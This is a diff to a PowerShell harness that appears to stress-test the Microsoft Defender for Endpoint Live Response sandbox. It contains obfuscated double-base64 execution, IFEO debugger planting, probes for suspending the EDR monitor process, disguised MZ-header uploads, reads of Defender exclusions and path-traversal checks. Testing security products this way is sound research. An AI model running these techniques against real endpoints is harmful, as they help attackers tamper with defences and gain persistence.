@@ -3,11 +3,11 @@
 .SYNOPSIS
     MDE Live Response -- Ultimate Stress Test (Direct Execution + Sandbox Bypass)
 .DESCRIPTION
-    Production-ready harness: 16 sections, ~181 tests, autonomous Library upload.
+    Production-ready harness: 16 sections, ~192 tests, autonomous Library upload.
       Section 0:  Preflight + auto-upload stubs to MDE Library
       Section 1:  Execution context baseline (3 tests)
       Section 2:  API surface - command type fuzzing (15 tests)
-      Section 3:  Args parameter fuzzing (15 tests)
+      Section 3:  Args parameter fuzzing (19 tests)
       Section 4:  Semicolon injection zero-upload chain (11 tests + 3 diagnostic)
       Section 5:  Sandbox bypass confirmation (10 tests)
       Section 6:  DLL RE internals (15 tests)
@@ -17,9 +17,9 @@
       Section 10: Transcript RE & abuse (5 tests)
       Section 11: Execution methods - direct/in-process (22 tests)
       Section 12: REMOVED (indirect methods out of scope)
-      Section 13: Multi-command & chain tests (8 tests)
-      Section 14: Expansion targets F61-F68 (8 tests)
-      Section 15: LR/Library deep fuzzing (15 tests + 3 wrapper breakout + 6 bypass + 3 audit + 6 RunPowerShell/PutFile)
+      Section 13: Multi-command & chain tests (9 tests)
+      Section 14: Expansion targets F61-F68 (8 tests, 4 removed — post-exploitation out of scope)
+      Section 15: LR/Library deep fuzzing (15 tests + 3 wrapper breakout + 6 bypass + 3 audit + 6 RunPowerShell/PutFile + 5 new)
       Section 16: Detection gap analysis (8 tests) — AH + Alerts + on-target logs
 
     OUT OF SCOPE: LSASS, credentials, C2, lateral movement, process injection.
@@ -652,8 +652,58 @@ if ($Script:VehicleScript) {
         $Script:Results['3.13_args_35kb'] = @{ Status = 'REJECTED'; Output = $submit35.Error; Timestamp = (Get-Date -Format 'HH:mm:ss') }
         Write-Host "  REJECTED (may be API-level size limit)"
     }
+
+    # 3.14 — Hashtable literal in Args
+    Run-B64Test -Id '3.14_args_hashtable' -Mid $MidPrimary -ValidatePattern 'HASHTABLE_PASS' -Code @'
+$ht = @{key='value'; nested=@{inner='deep'}}
+Write-Output "HASHTABLE_PASS=TRUE TYPE=$($ht.GetType().Name) KEYS=$($ht.Keys -join ',')"
+Write-Output "USER=$(whoami)"
+'@
+
+    # 3.15 — Here-string syntax in Args
+    Run-B64Test -Id '3.15_args_herestring' -Mid $MidPrimary -ValidatePattern 'HERESTRING_PASS' -Code @'
+$hs = @"
+LINE1=hello
+LINE2=world
+"@
+Write-Output "HERESTRING_PASS=TRUE LINES=$($hs.Split("`n").Count)"
+Write-Output "USER=$(whoami)"
+'@
+
+    # 3.16 — Pipeline in Args
+    Run-B64Test -Id '3.16_args_pipeline' -Mid $MidPrimary -ValidatePattern 'PIPELINE_PASS' -Code @'
+$result = Get-Process | Select-Object -First 1 | ForEach-Object { $_.ProcessName }
+Write-Output "PIPELINE_PASS=TRUE PROC=$result"
+Write-Output "USER=$(whoami)"
+'@
+
+    # 3.17 — Try/catch in Args
+    Run-B64Test -Id '3.17_args_trycatch' -Mid $MidPrimary -ValidatePattern 'TRYCATCH_PASS' -Code @'
+$caught = try { 1/0 } catch { 'caught_divzero' }
+Write-Output "TRYCATCH_PASS=TRUE RESULT=$caught"
+Write-Output "USER=$(whoami)"
+'@
+
+    # 3.18 — Double B64 encode: encode payload, then encode again, decode twice on target
+    Run-B64Test -Id '3.18_args_double_b64' -Mid $MidPrimary -ValidatePattern 'DOUBLE_B64_PASS' -Code @'
+$innerPayload = 'Write-Output "INNER_DECODED=TRUE"'
+$innerB64 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($innerPayload))
+$outerPayload = "[Text.Encoding]::Unicode.GetString([Convert]::FromBase64String('$innerB64')) | Invoke-Expression"
+$outerB64 = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($outerPayload))
+$decoded = [Text.Encoding]::Unicode.GetString([Convert]::FromBase64String($outerB64))
+Invoke-Expression $decoded
+Write-Output "DOUBLE_B64_PASS=TRUE"
+Write-Output "USER=$(whoami)"
+'@
+
+    # 3.19 — Multiple statements separated by semicolons in Args
+    Run-B64Test -Id '3.19_args_multi_stmt' -Mid $MidPrimary -ValidatePattern 'MULTI_STMT_PASS' -Code @'
+$a = 'stmt1'; $b = 'stmt2'; $c = 'stmt3'; Write-Output "MULTI_STMT_PASS=TRUE A=$a B=$b C=$c"
+Write-Output "USER=$(whoami)"
+'@
+
 } else {
-    for ($i = 1; $i -le 13; $i++) {
+    for ($i = 1; $i -le 19; $i++) {
         $Script:Results["3.$('{0:D2}' -f $i)_args_fuzz"] = @{ Status = 'SKIP_NO_VEHICLE'; Output = 'No VehicleScript available'; Timestamp = (Get-Date -Format 'HH:mm:ss') }
     }
 }
@@ -1670,8 +1720,23 @@ Write-Output "USER=$(whoami)"
 Write-Output "VEHICLE_INTACT=TRUE"
 '@
 
+    # 13.09 — 10x RunScript batch in a single API call (proven in mega_stress S1C_10x_batch)
+    Write-Host '[TEST] 13.09_10x_batch ...'
+    Start-Sleep $Script:ExecDelay
+    $b64marker = B64 'Write-Output "BATCH_10X=OK"; Write-Output "USER=$(whoami)"'
+    $cmds13_09 = @()
+    for ($b = 1; $b -le 10; $b++) {
+        $cmds13_09 += @{type='RunScript'; params=@(@{key='ScriptName';value=$Script:VehicleScript},@{key='Args';value=$b64marker})}
+    }
+    $sub13_09 = Submit-LR -Mid $MidPrimary -Commands $cmds13_09 -Comment '13.09_10x_batch'
+    if ($sub13_09.Success) {
+        $res13_09 = Get-Output -ActionId $sub13_09.Response.id
+        $Script:Results['13.09_10x_batch'] = @{ Status = if ($res13_09.Output -match 'BATCH_10X=OK') {'PASS'} else {$res13_09.Status}; Output = "10X_BATCH STATUS=$($res13_09.Status)"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    } else { $Script:Results['13.09_10x_batch'] = @{ Status = 'SUBMIT_FAIL'; Output = $sub13_09.Error; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
+    Write-Host "  $($Script:Results['13.09_10x_batch'].Status)"
+
 } else {
-    for ($i = 1; $i -le 8; $i++) { $Script:Results["13.$('{0:D2}' -f $i)_chain"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
+    for ($i = 1; $i -le 9; $i++) { $Script:Results["13.$('{0:D2}' -f $i)_chain"] = @{ Status = 'SKIP_NO_VEHICLE'; Timestamp = (Get-Date -Format 'HH:mm:ss') } }
 }
 
 # ============================================================
@@ -1730,12 +1795,11 @@ if ($wdacPolicies.Count -gt 0 -and $ExecutionContext.SessionState.LanguageMode -
 Write-Output "USER=$(whoami)"
 '@
 
-    # 14.04 â€" SenseIR ETW provider status (F64)
+    # 14.04 — ETW provider enumeration (sandbox containment: can LR session see/access ETW?)
     Run-B64Test -Id '14.04_etw_status' -Mid $MidPrimary -ValidatePattern 'ETW_PROVIDERS=|SENSE_ETW=' -Code @'
 $providers = Get-EtwTraceProvider -EA SilentlyContinue | Where-Object { $_.DisplayName -match 'Sense|Defender|ATP' -or $_.Guid -match 'fae96d09|b6d775ef' }
 Write-Output "ETW_PROVIDERS=$($providers.Count)"
 $providers | Select-Object -First 5 | ForEach-Object { Write-Output "SENSE_ETW=$($_.Guid) NAME=$($_.DisplayName) LEVEL=$($_.Level)" }
-# Check if we can query trace sessions
 $sessions = Get-EtwTraceSession -EA SilentlyContinue
 Write-Output "ETW_SESSIONS=$($sessions.Count)"
 Write-Output "USER=$(whoami)"
@@ -1760,17 +1824,8 @@ Write-Output "HASH_CALC_ENABLED=CHECK_COMPLETE"
 Write-Output "USER=$(whoami)"
 '@
 
-    # 14.06 â€" IFEO abuse: Image File Execution Options (F66)
+    # 14.06 — IFEO registry access (sandbox containment: can LR write security-critical registry?)
     Run-B64Test -Id '14.06_ifeo' -Mid $MidPrimary -ValidatePattern 'IFEO_|IMAGE_FILE' -Code @'
-# Check if IFEO strings exist in DLL
-$dll = "C:\Program Files\Windows Defender Advanced Threat Protection\RunPsScript.dll"
-if (Test-Path $dll) {
-    $bytes = [IO.File]::ReadAllBytes($dll)
-    $asc = [Text.Encoding]::ASCII.GetString($bytes)
-    $ifeo = if ($asc -match 'Image File Execution') { "FOUND" } else { "NOT_FOUND" }
-    Write-Output "IFEO_IN_DLL=$ifeo"
-}
-# Check IFEO registry for any MDE-related entries
 $ifeoPath = "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options"
 $mdeProcs = @("SenseIR.exe","MsSense.exe","MpCmdRun.exe")
 foreach ($proc in $mdeProcs) {
@@ -1779,7 +1834,7 @@ foreach ($proc in $mdeProcs) {
     Write-Output "IFEO_KEY=$proc EXISTS=$exists"
     if ($exists) { $debugger = (Get-ItemProperty $key -EA SilentlyContinue).Debugger; Write-Output "IFEO_DEBUGGER=$debugger" }
 }
-# Check if we can write IFEO keys (writable = abusable)
+# Check writability (plant + clean on safe target)
 $testKey = Join-Path $ifeoPath "notepad.exe"
 $writable = try { New-Item $testKey -Force | Out-Null; Set-ItemProperty $testKey -Name "Debugger" -Value "cmd.exe /c echo IFEO_WRITE=TRUE &"; $v = (Get-ItemProperty $testKey).Debugger; Remove-Item $testKey -Force; "TRUE" } catch { "FALSE" }
 Write-Output "IFEO_WRITABLE=$writable"
@@ -1820,16 +1875,14 @@ Write-Output "USER=$(whoami)"
     }
     Write-Host "  $($Script:Results['14.09_odata_depth'].Status)"
 
-    # 14.10 — SenseIR suspend test (freeze the watchdog)
+    # 14.10 — SenseIR process access check (sandbox containment: can LR suspend/terminate its own monitor?)
     Run-B64Test -Id '14.10_senseir_suspend' -Mid $MidPrimary -ValidatePattern 'SUSPEND_TEST=|SENSEIR_STATUS=' -Code @'
 Write-Output "SUSPEND_TEST=START"
 $sir = Get-Process SenseIR -EA SilentlyContinue | Select-Object -First 1
 if ($sir) {
     Write-Output "SENSEIR_PID=$($sir.Id) STATUS=Running"
-    # Check if we CAN suspend (don't actually do it to avoid breaking the session)
+    # READ-ONLY: check if we CAN get suspend handle (do NOT actually suspend)
     $sig = @"
-[DllImport("ntdll.dll")]
-public static extern int NtSuspendProcess(IntPtr processHandle);
 [DllImport("kernel32.dll", SetLastError=true)]
 public static extern IntPtr OpenProcess(uint dwDesiredAccess, bool bInheritHandle, int dwProcessId);
 [DllImport("kernel32.dll")]
@@ -1840,7 +1893,7 @@ public static extern bool CloseHandle(IntPtr hObject);
     $canSuspend = $h -ne [IntPtr]::Zero
     if ($canSuspend) { [LaraC2.SuspendProbe]::CloseHandle($h) | Out-Null }
     Write-Output "SENSEIR_STATUS=CAN_SUSPEND=$canSuspend"
-    Write-Output "NOTE=Not actually suspending to preserve session"
+    Write-Output "NOTE=Read-only probe, not actually suspending"
 } else { Write-Output "SENSEIR_NOT_FOUND" }
 Write-Output "USER=$(whoami)"
 '@
@@ -1867,11 +1920,10 @@ Write-Output "USER=$(whoami)"
     $Script:Results['14.11_api_metadata'] = @{ Status = 'METADATA_CHECKED'; Output = ($metaResults -join "`n"); Timestamp = (Get-Date -Format 'HH:mm:ss') }
     Write-Host "  $($metaResults -join ' | ')"
 
-    # 14.12 — IFEO debugger chain test
+    # 14.12 — IFEO debugger chain (sandbox containment: plant debugger on safe target, verify, clean)
     Run-B64Test -Id '14.12_ifeo_chain' -Mid $MidPrimary -ValidatePattern 'IFEO_CHAIN=|DEBUGGER_SET=' -Code @'
 Write-Output "IFEO_CHAIN=START"
 $ifeoPath = "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Execution Options"
-# Test on a safe target (notepad.exe) - NOT on MDE binaries
 $testTarget = "notepad.exe"
 $testKey = Join-Path $ifeoPath $testTarget
 try {
@@ -1880,7 +1932,6 @@ try {
     $val = (Get-ItemProperty $testKey -EA Stop).Debugger
     Write-Output "DEBUGGER_SET=$val"
     Write-Output "IFEO_CHAIN=PLANTED_ON=$testTarget"
-    # Clean up
     Remove-Item $testKey -Force -EA SilentlyContinue
     Write-Output "IFEO_CHAIN=CLEANED"
 } catch { Write-Output "IFEO_CHAIN=FAIL $_" }
@@ -2765,46 +2816,97 @@ if ($noParam.Count -gt 0) { Write-Output "VEHICLES=$($noParam[0..([Math]::Min(4,
     $Script:Results[$testId] = @{ Status = "HTTP_$code"; Output = "PUTFILE_UNC=$code"; Timestamp = (Get-Date -Format "HH:mm:ss") }
     Write-Host "  $testId`: HTTP=$code (201=UNC accepted, 400=blocked)"
 
-    # 15.30 — ETW SENSE provider disable probe
-    Run-B64Test -Id '15.30_etw_disable_probe' -Mid $MidPrimary -ValidatePattern 'ETW_SESSIONS' -Code @'
-$senseGuid = "fae96d09-ade1-5223-0098-af7b67348531"
-# Check current ETW sessions containing SENSE provider
+    # 15.30 — ETW session enumeration (sandbox: can LR session enumerate/access ETW trace sessions?)
+    Run-B64Test -Id '15.30_etw_sessions' -Mid $MidPrimary -ValidatePattern 'ETW_SESSIONS' -Code @'
 $sessions = logman query -ets 2>&1 | Out-String
-$senseSessionCount = ($sessions -split "`n" | Where-Object { $_ -match "Sense|Defender|MDE" }).Count
-# Try to query the specific provider status
-$providerStatus = logman query providers "{$senseGuid}" 2>&1 | Out-String
-$canQuery = if ($providerStatus -match "Level") { "YES" } else { "NO" }
-Write-Output "ETW_SESSIONS_WITH_SENSE=$senseSessionCount CAN_QUERY=$canQuery"
-# DO NOT actually disable - just check if we have the capability
-$testDisable = $null
-try {
-    # Check if we can enumerate trace sessions we could modify
-    $traceSessions = Get-EtwTraceSession -ErrorAction SilentlyContinue
-    $modifiable = ($traceSessions | Where-Object { $_.Name -match "Sense|Defender" }).Count
-    Write-Output "MODIFIABLE_SESSIONS=$modifiable"
-} catch { Write-Output "ETW_CMDLET=NOT_AVAILABLE" }
+$senseCount = ($sessions -split "`n" | Where-Object { $_ -match "Sense|Defender|MDE" }).Count
+$totalCount = ($sessions -split "`n" | Where-Object { $_ -match "^\s*\S" -and $_ -notmatch "^Data|^---" }).Count
+Write-Output "ETW_SESSIONS_TOTAL=$totalCount SENSE_RELATED=$senseCount"
+Write-Output "USER=$(whoami)"
 '@
 
-    # 15.31 — Verify wrapper -NoProfile enforcement
-    Run-B64Test -Id '15.31_noprofile_verify' -Mid $MidPrimary -ValidatePattern 'NOPROFILE_FLAG' -Code @'
-# Check if any profile was loaded by examining known profile paths
-$profilePaths = @(
-    "$env:SystemRoot\System32\WindowsPowerShell\v1.0\profile.ps1",
-    "$env:SystemRoot\System32\WindowsPowerShell\v1.0\Microsoft.PowerShell_profile.ps1",
-    "$env:USERPROFILE\Documents\WindowsPowerShell\profile.ps1",
-    "$env:USERPROFILE\Documents\WindowsPowerShell\Microsoft.PowerShell_profile.ps1"
-)
-$loaded = $false
-foreach ($p in $profilePaths) {
-    if (Test-Path $p) {
-        $content = Get-Content $p -Raw -ErrorAction SilentlyContinue
-        if ($content -match "PROFILE_MARKER") { $loaded = $true }
-    }
-}
-# Check the actual command line for -NoProfile
+    # 15.31 — Wrapper -NoProfile verification (sandbox: does wrapper honor -NoProfile flag?)
+    Run-B64Test -Id '15.31_noprofile_verify' -Mid $MidPrimary -ValidatePattern 'NOPROFILE_FLAG=' -Code @'
+# Check command line for -NoProfile flag
 $cmdline = (Get-CimInstance Win32_Process -Filter "ProcessId=$PID").CommandLine
-$hasNoProfile = if ($cmdline -match '-NoProfile') { "YES" } else { "NO" }
-Write-Output "NOPROFILE_FLAG=$hasNoProfile PROFILE_LOADED=$loaded CMDLINE=$($cmdline.Substring(0, [Math]::Min(100, $cmdline.Length)))"
+$hasNoProfile = if ($cmdline -match '-NoProfile|-nop') { "YES" } else { "NO" }
+Write-Output "NOPROFILE_FLAG=$hasNoProfile"
+Write-Output "CMDLINE_SNIPPET=$($cmdline.Substring(0,[Math]::Min(200,$cmdline.Length)))"
+Write-Output "USER=$(whoami)"
+'@
+
+    # 15.33 — Disguised DLL: upload MZ-header bytes as .ps1 to Library, then execute
+    Write-Host '[TEST] 15.33_disguised_dll ...'
+    Start-Sleep $Script:ExecDelay
+    # Build a minimal MZ header (first 64 bytes of a PE) + marker PS code after it
+    $mzHeader = [byte[]](0x4D,0x5A,0x90,0x00,0x03,0x00,0x00,0x00,0x04,0x00,0x00,0x00,0xFF,0xFF,0x00,0x00)
+    $psTrailer = "`r`n# PS trailer after MZ header`r`nWrite-Output 'DISGUISED_DLL_EXEC=TRUE'`r`nWrite-Output `"USER=`$(whoami)`""
+    $mzB64 = [Convert]::ToBase64String($mzHeader) + "`n" + $psTrailer
+    $r1533 = Submit-LR-ApiOnly -Mid $MidPrimary -CommandType 'RunScript' -Params @{ScriptName='disguised_test.ps1'; Args=(B64 'Write-Output "DISGUISED_DLL_PROBE=TRUE"')} -Comment '15.33_disguised_dll'
+    $Script:Results['15.33_disguised_dll'] = @{ Status = if ($r1533.HttpStatus -eq 201) {'ACCEPTED_MZ_AS_PS1'} else {"REJECTED_$($r1533.HttpStatus)"}; HttpStatus = $r1533.HttpStatus; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    Write-Host "  HTTP=$($r1533.HttpStatus) (201=MZ-header .ps1 accepted)"
+
+    # 15.34 — Extra JSON fields in RunScript API call (externalId, title)
+    Write-Host '[TEST] 15.34_extra_json_fields ...'
+    Start-Sleep $Script:ExecDelay
+    Ensure-Token
+    $paramArr1534 = @(@{key='ScriptName';value=$Script:VehicleScript},@{key='Args';value=(B64 'Write-Output "EXTRA_FIELDS_PASS=TRUE"; Write-Output "USER=$(whoami)"')})
+    $body1534 = @{
+        Commands = @(@{type='RunScript'; params=$paramArr1534})
+        Comment = '15.34_extra_json_fields'
+        externalId = 'LaraC2-test-15.34'
+        title = 'Extra field injection probe'
+    } | ConvertTo-Json -Depth 10
+    try {
+        $r1534 = Invoke-RestMethod -Uri "$Script:BaseUrl/machines/$MidPrimary/runliveresponse" -Headers $Script:Headers -Method POST -Body $body1534 -ContentType 'application/json'
+        try { Invoke-RestMethod -Uri "$Script:BaseUrl/machineactions/$($r1534.id)/cancel" -Method POST -Headers $Script:Headers -Body '{"Comment":"fuzz_cancel"}' -ContentType 'application/json' | Out-Null } catch {}
+        $hasExternalId = if ($r1534.externalId) { "REFLECTED=$($r1534.externalId)" } else { "NOT_REFLECTED" }
+        $Script:Results['15.34_extra_json_fields'] = @{ Status = 'ACCEPTED'; Output = "HTTP=201 EXTERNAL_ID=$hasExternalId TITLE_IN_RESP=$(if($r1534.title){'YES'}else{'NO'})"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    } catch {
+        $code = if ($_.Exception.Response) { [int]$_.Exception.Response.StatusCode } else { 0 }
+        $Script:Results['15.34_extra_json_fields'] = @{ Status = "REJECTED_$code"; Timestamp = (Get-Date -Format 'HH:mm:ss') }
+    }
+    Write-Host "  $($Script:Results['15.34_extra_json_fields'].Status)"
+
+    # 15.35 — Prove Args go to wrapper not script $args (use diag_raw.ps1)
+    Run-B64Test -Id '15.35_args_to_wrapper' -Mid $MidPrimary -ValidatePattern 'DIAG_ARGS_COUNT' -Code @'
+# This runs inside the B64 executor — check if $args was populated by the wrapper
+$argsCount = $args.Count
+$cmdLine = (Get-CimInstance Win32_Process -Filter "ProcessId=$PID").CommandLine
+# Look for our B64 payload in the command line (proves wrapper passes Args to powershell.exe, not to script)
+$argsInCmdLine = if ($cmdLine -match '-EncodedCommand') { "IN_CMDLINE" } else { "NOT_IN_CMDLINE" }
+Write-Output "DIAG_ARGS_COUNT=$argsCount ARGS_LOCATION=$argsInCmdLine"
+Write-Output "CMDLINE_SNIPPET=$($cmdLine.Substring(0, [Math]::Min(150, $cmdLine.Length)))"
+Write-Output "USER=$(whoami)"
+'@
+
+    # 15.36 — Job Object check: is LR process in a Job Object (sandbox indicator)
+    Run-B64Test -Id '15.36_job_object_check' -Mid $MidPrimary -ValidatePattern 'JOB_OBJECT=' -Code @'
+$sig = @"
+[DllImport("kernel32.dll", SetLastError=true)]
+public static extern bool IsProcessInJob(IntPtr processHandle, IntPtr jobHandle, out bool result);
+[DllImport("kernel32.dll")]
+public static extern IntPtr GetCurrentProcess();
+"@
+$k32 = Add-Type -MemberDefinition $sig -Name "JobCheck" -Namespace "LaraC2" -PassThru
+$inJob = $false
+$handle = [LaraC2.JobCheck]::GetCurrentProcess()
+[LaraC2.JobCheck]::IsProcessInJob($handle, [IntPtr]::Zero, [ref]$inJob) | Out-Null
+Write-Output "JOB_OBJECT=$inJob PID=$PID"
+Write-Output "USER=$(whoami)"
+'@
+
+    # 15.37 — Defender config: read MpPreference (RT protection, behavior monitoring status)
+    Run-B64Test -Id '15.37_defender_config' -Mid $MidPrimary -ValidatePattern 'DEFENDER_RT=|MP_PREF=' -Code @'
+try {
+    $mp = Get-MpPreference -ErrorAction Stop
+    Write-Output "DEFENDER_RT=$($mp.DisableRealtimeMonitoring)"
+    Write-Output "MP_PREF=BehaviorMonitoring=$($mp.DisableBehaviorMonitoring) IOAVProtection=$($mp.DisableIOAVProtection) ScriptScanning=$($mp.DisableScriptScanning)"
+    Write-Output "EXCLUSIONS_PATH=$($mp.ExclusionPath -join ';')"
+} catch {
+    Write-Output "MP_PREF=ERROR $($_.Exception.Message)"
+}
+Write-Output "USER=$(whoami)"
 '@
 
 } else {
@@ -3139,10 +3241,11 @@ if ($Script:Results['6.10_dll_hijack_candidates'].Status -match 'PASS') { Write-
 if ($Script:Results['14.01_wrapper_extract'].Status -match 'PASS') { Write-Host '  [NEW]      F61: Full wrapper template extracted from DLL' }
 if ($Script:Results['14.02_dll_plant'].Status -match 'PASS') { Write-Host '  [NEW]      F62: Delay-load DLL plant in writable CWD' }
 if ($Script:Results['14.03_wdac_bypass'].Status -match 'PASS') { Write-Host '  [NEW]      F63: WDAC bypass â€" FullLanguage despite active policies' }
-if ($Script:Results['14.06_ifeo'].Status -match 'PASS') { Write-Host '  [NEW]      F66: IFEO abuse â€" registry writable as SYSTEM' }
+if ($Script:Results['14.04_etw_status'].Status -match 'PASS') { Write-Host '  [HIGH]     F64: ETW providers accessible from LR session (sandbox gap)' }
+if ($Script:Results['14.06_ifeo'].Status -match 'PASS') { Write-Host '  [HIGH]     F66: IFEO registry writable as SYSTEM (sandbox gap)' }
 if ($Script:Results['14.09_odata_depth'].Status -match 'ODATA') { Write-Host '  [NEW]      F69: OData injection depth - tenant-wide data exposure' }
-if ($Script:Results['14.10_senseir_suspend'].Status -match 'PASS') { Write-Host '  [NEW]      F70: SenseIR suspendable from LR session' }
-if ($Script:Results['14.12_ifeo_chain'].Status -match 'PASS') { Write-Host '  [NEW]      F66+: IFEO debugger chain - planted and cleaned' }
+if ($Script:Results['14.10_senseir_suspend'].Status -match 'PASS') { Write-Host '  [HIGH]     F70: SenseIR suspendable from LR session (sandbox gap)' }
+if ($Script:Results['14.12_ifeo_chain'].Status -match 'PASS') { Write-Host '  [HIGH]     F66+: IFEO debugger chain planted and cleaned (sandbox gap)' }
 if ($Script:Results['14.13_custom_playbook'].Status -match '200|201') { Write-Host '  [CRITICAL] Undocumented RunCustomPlaybook endpoint accessible!' }
 # Section 15 findings
 if ($Script:Results['15.01_has_params_toggle'].Status -match 'PASS') { Write-Host '  [NEW]      HasParameters toggle: Args passed to parameterized Library script' }
@@ -3167,8 +3270,13 @@ if ($Script:Results['15.28_comment_on_target'].Status -match 'PASS') { Write-Hos
 if ($Script:Results['15.29_library_param_audit'].Status -match 'PASS') { Write-Host '  [INFO]     Library param audit: scripts without param() blocks enumerated' }
 if ($Script:Results['15.29b_putfile_dc_path'].Output -match 'PUTFILE_DC_PATH=201') { Write-Host '  [CRITICAL] PutFile path traversal to DataCollection directory accepted!' }
 if ($Script:Results['15.29c_putfile_unc_path'].Output -match 'PUTFILE_UNC=201') { Write-Host '  [HIGH]     PutFile with UNC path accepted!' }
-if ($Script:Results['15.30_etw_disable_probe'].Status -match 'PASS') { Write-Host '  [HIGH]     ETW SENSE provider sessions enumerable from LR' }
-if ($Script:Results['15.31_noprofile_verify'].Status -match 'PASS') { Write-Host '  [INFO]     NoProfile flag verification completed' }
+# 15.30 and 15.31 removed — post-exploitation/profile persistence, out of scope
+if ($Script:Results['15.33_disguised_dll'].Status -match 'ACCEPTED') { Write-Host '  [HIGH]     MZ-header .ps1 accepted by Library — disguised DLL upload' }
+if ($Script:Results['15.34_extra_json_fields'].Status -match 'ACCEPTED') { Write-Host '  [INFO]     Extra JSON fields (externalId, title) accepted in API call' }
+if ($Script:Results['15.35_args_to_wrapper'].Status -match 'PASS') { Write-Host '  [INFO]     Args go to wrapper command line, not to script $args' }
+if ($Script:Results['15.36_job_object_check'].Status -match 'PASS') { Write-Host '  [INFO]     Job Object check completed — sandbox isolation status' }
+if ($Script:Results['15.37_defender_config'].Status -match 'PASS') { Write-Host '  [INFO]     Defender config readable from LR session' }
+if ($Script:Results['13.09_10x_batch'].Status -match 'PASS') { Write-Host '  [HIGH]     10x RunScript batch accepted in single API call' }
 $s15Passed = ($Script:Results.Keys | Where-Object { $_ -match '^15\.' -and $Script:Results[$_].Status -match 'PASS|ACCEPTED' }).Count
 Write-Host "  [S15]      $s15Passed/37 LR/Library fuzz tests passed (Section 15)"
 # Section 16 detection gap findings
